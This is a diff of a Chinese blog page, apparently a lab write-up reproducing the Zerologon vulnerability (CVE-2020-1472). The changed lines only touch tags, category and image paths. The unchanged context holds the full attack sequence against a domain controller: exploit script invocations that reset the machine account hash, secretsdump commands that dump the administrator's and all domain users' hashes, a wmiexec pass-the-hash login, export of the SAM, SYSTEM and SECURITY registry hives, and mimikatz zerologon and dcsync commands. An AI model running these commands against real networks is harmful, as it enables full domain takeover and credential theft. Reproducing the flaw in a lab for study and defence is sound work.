@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="内网渗透,域渗透,域渗透,漏洞复现,提权,域控," />
+    <meta name="keywords" content="域渗透,漏洞复现,提权,域渗透," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
-            内网渗透
+          <a href="/categories/%E5%9F%9F%E6%B8%97%E9%80%8F/">
+            域渗透
           </a>
       </span>
     
@@ -263,42 +263,42 @@
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python3 zerologon_tester.py puma 192.168.216.160</span><br></pre></td></tr></table></figure>
 
 <p>success,存在漏洞</p>
-<p><img src="/images/notes/068/image-20220331164417000.png" alt="image-20220331164417000"></p>
+<p><img src="/images/notes/066/image-20220331164417000.png" alt="image-20220331164417000"></p>
 <p>2.置空域控的机器账号的hash</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line">1.置空域控的机器账号的hash命令</span><br><span class="line">python3 cve-2020-1472-exploit.py puma 192.168.216.160</span><br><span class="line">python3 cve-2020-1472-exploit.py 域控计算机名 域控ip</span><br><span class="line"></span><br><span class="line">下面命令为在复现中观察置空前后域控机器账号hash ：</span><br><span class="line">#查询域控的机器用户哈希</span><br><span class="line">python3 secretsdump.py wtf.com/admin:pass1234!@192.168.216.160 -just-dc-user &quot;puma$&quot;</span><br><span class="line"></span><br><span class="line">python3 secretsdump.py 域/用户名:密码@192.168.216.160 -just-dc-user &quot;puma$&quot;</span><br><span class="line">#攻击，使域控的机器账号哈希置为空</span><br><span class="line">python3 cve-2020-1472-exploit.py puma 192.168.216.160</span><br><span class="line"> </span><br><span class="line">#再次查询域控的机器用户哈希，可以看到，已经变为空了</span><br><span class="line">python3 secretsdump.py wtf.com/admin:pass1234!@192.168.216.160 -just-dc-user &quot;puma$&quot;</span><br></pre></td></tr></table></figure>
 
 <p>原来没置空前的域控机器账号hash</p>
-<p><img src="/images/notes/068/image-20220331164417001.png" alt="image-20220331164417001"></p>
+<p><img src="/images/notes/066/image-20220331164417001.png" alt="image-20220331164417001"></p>
 <p>攻击，使域控的机器账号哈希置为空</p>
-<p><img src="/images/notes/068/image-20220331164417002.png" alt="image-20220331164417002"></p>
+<p><img src="/images/notes/066/image-20220331164417002.png" alt="image-20220331164417002"></p>
 <p>3.获取目标域控hash</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">在置空hash攻击成功之后目标域控的机器账号的hash已经为空</span><br><span class="line">默认为空的hash值为：aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0</span><br><span class="line">此时可以通过置空hash连接</span><br><span class="line">#使用机器账号，哈希为空连接，到此可以到处任意用户的hash,比如这里导出administrator用户的哈希</span><br><span class="line">python3 secretsdump.py &quot;wtf/puma$&quot;@192.168.216.160 -hashes aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0 -just-dc-user &quot;administrator&quot;</span><br><span class="line">#然后用administrator用户的哈希连接域控</span><br><span class="line">python3 wmiexec.py -hashes aad3b435b51404eeaad3b435b51404ee:435ef1fdf29ac2790fc5b0c41c617bc0 wtf.com/administrator@192.168.216.160 </span><br><span class="line">#导出所有用户hash（慎用，根据目标域控大小来决定）：</span><br><span class="line">python3 secretsdump.py &quot;wtf/puma$&quot;@192.168.216.160  -no-pass</span><br></pre></td></tr></table></figure>
 
 <p>导出administrator用户的hash</p>
-<p><img src="/images/notes/068/image-20220331164417003.png" alt="image-20220331164417003"></p>
+<p><img src="/images/notes/066/image-20220331164417003.png" alt="image-20220331164417003"></p>
 <p>导出域内所有用户hash</p>
-<p><img src="/images/notes/068/image-20220331164417004.png" alt="image-20220331164417004"></p>
+<p><img src="/images/notes/066/image-20220331164417004.png" alt="image-20220331164417004"></p>
 <p>在得到域控上的administratorhash之后就可以进行hash smb连接了。<br>smb 连接需要用到得hash</p>
-<p><img src="/images/notes/068/image-20220331164417005.png" alt="image-20220331164417005"></p>
+<p><img src="/images/notes/066/image-20220331164417005.png" alt="image-20220331164417005"></p>
 <p>使用wmiexec进行hash连接</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python3 wmiexec.py -hashes aad3b435b51404eeaad3b435b51404ee:435ef1fdf29ac2790fc5b0c41c617bc0 wtf.com/administrator@192.168.216.160 </span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/068/image-20220331164417006.png" alt="image-20220331164417006"></p>
+<p><img src="/images/notes/066/image-20220331164417006.png" alt="image-20220331164417006"></p>
 <p>还原置空前机器账号原始hash<br>获取机器账号原始hash</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line">有两种方法：</span><br><span class="line">第一种之间使用secretsdump 获取机器账号原始hash：</span><br><span class="line">利用secretsdump.py调用自带的-use-vss参数，即可启动卷影复制服务volume shadow copy (VSS) ,从而获得计算机原始的哈希</span><br><span class="line">//python3 secretsdump.py &quot;wtf/puma$&quot;@192.168.216.160 -hashes aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0 -use-vss</span><br><span class="line"></span><br><span class="line">第二种：</span><br><span class="line">1.需要先获取域控上的sam数据库文件：</span><br><span class="line">导出</span><br><span class="line">reg save hklm\sam sam.save</span><br><span class="line">reg save hklm\system system.save</span><br><span class="line">reg save hklm\security security.save</span><br><span class="line">下载导出的文件到本地</span><br><span class="line">get sam.save</span><br><span class="line">get system.save</span><br><span class="line">get security.save</span><br></pre></td></tr></table></figure>
 
 <p>导出并且下载</p>
-<p><img src="/images/notes/068/image-20220331164417007.png" alt="image-20220331164417007"></p>
+<p><img src="/images/notes/066/image-20220331164417007.png" alt="image-20220331164417007"></p>
 <p>使用secretsdump.py 得到ntds.dit中的机器账号原始hash</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">2.恢复ntds.dit中的计算机hash</span><br><span class="line">python3 secretsdump.py  -sam sam.save -system system.save -security security.save LOCAL</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/068/image-20220331164417008.png" alt="image-20220331164417008"></p>
+<p><img src="/images/notes/066/image-20220331164417008.png" alt="image-20220331164417008"></p>
 <p>最后使用reinstall_original_pw.py脚本恢复原hash</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">最后使用reinstall_original_pw.py恢复原来的hash</span><br><span class="line">python3 reinstall_original_pw.py puma 192.168.216.160 61c90e8999c3b24bf6b1efcd17c00ef7</span><br><span class="line"></span><br><span class="line">如果不恢复域控机器账号原hash，在域控重启后由于还是空密码hash，可能会导致域控出现问题</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/068/image-20220331164417009.png" alt="image-20220331164417009"></p>
+<p><img src="/images/notes/066/image-20220331164417009.png" alt="image-20220331164417009"></p>
 <p>恢复后再使用获取域控hash已经不成功了。</p>
-<p><img src="/images/notes/068/image-20220331164417010.png" alt="image-20220331164417010"></p>
+<p><img src="/images/notes/066/image-20220331164417010.png" alt="image-20220331164417010"></p>
 <p>同样使用新版本的mimikatz也可以对此漏洞进行攻击</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">lsadump::zerologon /target:192.168.216.160 /account:puma$</span><br><span class="line">lsadump::dcsync /domian:wtf.com /dc:puma /user:administrator /authuser:puma$ /authdomain:wtf /acthpassword</span><br><span class="line"></span><br><span class="line">#如果当前主机在域环境中，则target这里可以直接使用FQDN</span><br><span class="line">lsadump::zerologon /target:win2008.xie.com /ntlm /null /account:win2008$ /exploit</span><br><span class="line"></span><br><span class="line">#如果当前主机不在域环境中，则target这里可以直接指定ip</span><br><span class="line">lsadump::zerologon /target:192.168.10.131 /ntlm /null /account:win2008$ /exploit</span><br></pre></td></tr></table></figure>
 
@@ -345,12 +345,6 @@
           <i class="iconfont icon-06tags"></i>标签: 
           
           <span class="span--tag">
-            <a href="/tags/%E5%9F%9F%E6%B8%97%E9%80%8F/">
-              #域渗透
-            </a>
-          </span>
-          
-          <span class="span--tag">
             <a href="/tags/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">
               #漏洞复现
             </a>
@@ -363,8 +357,8 @@
           </span>
           
           <span class="span--tag">
-            <a href="/tags/%E5%9F%9F%E6%8E%A7/">
-              #域控
+            <a href="/tags/%E5%9F%9F%E6%B8%97%E9%80%8F/">
+              #域渗透
             </a>
           </span>
           
